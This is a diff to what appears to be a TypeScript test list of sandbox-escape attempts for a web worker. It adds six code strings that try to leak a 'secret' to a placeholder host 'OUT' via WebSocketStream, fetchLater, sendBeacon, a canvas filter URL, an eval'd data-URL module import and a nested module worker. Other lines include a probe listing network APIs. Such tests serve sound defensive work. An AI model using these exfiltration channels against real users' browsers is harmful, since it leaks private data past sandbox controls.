@@ -37,6 +37,12 @@ export const ATTACKS: readonly Attack[] = [
   inWorker('another address', "location.href = 'OUT/go?secret'"),
   inWorker('what is kept in the browser', "const d = indexedDB.open('x'); await new Promise((a, b) => { d.onsuccess = a; d.onerror = b; })"),
   inWorker('what is kept for the network', "const c = await caches.open('x'); await c.add(new Request('OUT/cache?secret', { mode: 'no-cors' }))"),
+  inWorker('a socket as a stream', "const s = new WebSocketStream('OUT/stream?secret'.replace('http', 'ws')); await s.opened"),
+  inWorker('a request for later', "fetchLater('OUT/later?secret', { activateAfter: 0 }); await new Promise((a) => setTimeout(a, 300))"),
+  inWorker('a beacon', "if (!navigator.sendBeacon('OUT/beacon?secret', 'x')) throw new Error('refused')"),
+  inWorker('a filter from a style', "const c = new OffscreenCanvas(9, 9).getContext('2d'); c.filter = 'url(OUT/filter?secret#x)'; c.fillRect(0, 0, 9, 9); await c.canvas.convertToBlob()", true),
+  inWorker('a module written out', "await (0, eval)(\"import('data:text/javascript,import(\`OUT/written?secret\`)')\")"),
+  inWorker('a module in a worker', "const w = new Worker('data:text/javascript,import(`OUT/inner?secret`)', { type: 'module' }); await new Promise((a, b) => { w.onmessage = a; w.onerror = b; })"),
   inWorker('other windows', "new BroadcastChannel('x').postMessage('secret')", true),
   inWorker('what was taken away, from its prototype', "let on = (0, eval)('this'); const found = []; while (on) { for (const n of ['fetch', 'XMLHttpRequest', 'WebSocket', 'importScripts', 'Worker', 'indexedDB', 'postMessage']) if (Object.getOwnPropertyDescriptor(on, n)?.value ?? Object.getOwnPropertyDescriptor(on, n)?.get) found.push(n); on = Object.getPrototypeOf(on); } if (found.length === 0) throw new Error('nothing left'); return found.join()", true),
 ];
